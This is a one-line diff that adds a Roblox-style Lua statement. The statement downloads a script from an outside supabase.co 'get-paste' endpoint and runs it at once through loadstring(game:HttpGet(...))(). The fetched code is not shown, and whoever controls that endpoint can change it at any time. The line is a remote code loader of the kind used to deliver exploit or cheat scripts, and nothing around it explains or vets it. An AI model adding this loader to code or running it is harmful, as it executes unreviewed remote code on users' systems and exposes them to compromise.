@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://msuelcjkfclhrnwuywte.supabase.co/functions/v1/get-paste?id=3a79f7c7-fcc5-4bc0-861b-f9e0c7c02fd8"))()
